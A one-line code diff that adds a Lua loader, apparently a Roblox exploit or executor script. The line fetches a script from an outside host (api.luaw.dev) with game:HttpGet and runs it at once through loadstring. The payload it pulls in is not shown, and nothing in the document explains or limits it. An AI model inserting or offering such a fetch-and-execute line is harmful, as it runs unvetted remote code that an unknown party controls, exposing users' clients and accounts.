@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://api.luaw.dev/scripts/b7924c197be38e01defaec12be9c6ba4.lua"))()
